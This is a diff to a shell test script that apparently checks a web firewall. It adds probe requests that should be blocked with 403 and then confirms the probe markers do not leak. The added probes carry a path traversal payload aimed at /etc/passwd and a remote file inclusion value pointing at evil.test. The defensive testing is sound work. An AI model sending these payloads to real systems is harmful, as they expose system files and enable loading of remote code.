@@ -211,7 +211,15 @@ leaks() {
   [ "$code" = 403 ] || fail "get W2${run_id}" "$code" "body"
   markers="${markers} W2${run_id}"
 
-  code=$(get "/x?invite=${qtoken}&probe=G6${run_id}&q=${sqli}")
+  code=$(get "/join/?invite=${qtoken}&probe=W3${run_id}&q=..%2F..%2Fetc%2Fpasswd")
+  [ "$code" = 403 ] || fail "get W3${run_id}" "$code" "body"
+  markers="${markers} W3${run_id}"
+
+  code=$(get "/welcome/?invite=${qtoken}&probe=W4${run_id}&q=_CONF%5Bpath%5D%3Dhttp%3A%2F%2Fevil.test")
+  [ "$code" = 403 ] || fail "get W4${run_id}" "$code" "body"
+  markers="${markers} W4${run_id}"
+
+  code=$(get "/join/x?invite=${qtoken}&probe=G6${run_id}&q=${sqli}")
   [ "$code" = 403 ] || fail "get G6${run_id}" "$code" "body"
   markers="${markers} G6${run_id}"
 
@@ -237,6 +245,8 @@ leaks() {
   if message_holds "V2${run_id}" "$qtoken" "$since"; then fail "message_holds V2${run_id}" "leak"; fi
   if message_holds "W1${run_id}" "$qtoken" "$since"; then fail "message_holds W1${run_id}" "leak"; fi
   if message_holds "W2${run_id}" "$qtoken" "$since"; then fail "message_holds W2${run_id}" "leak"; fi
+  if message_holds "W3${run_id}" "$qtoken" "$since"; then fail "message_holds W3${run_id}" "leak"; fi
+  if message_holds "W4${run_id}" "$qtoken" "$since"; then fail "message_holds W4${run_id}" "leak"; fi
   if message_holds "G6${run_id}" "$qtoken" "$since"; then fail "message_holds G6${run_id}" "leak"; fi
   if ! message_holds "G6${run_id}" 942100 "$since"; then fail "message_holds G6${run_id}" "no 942100"; fi
 
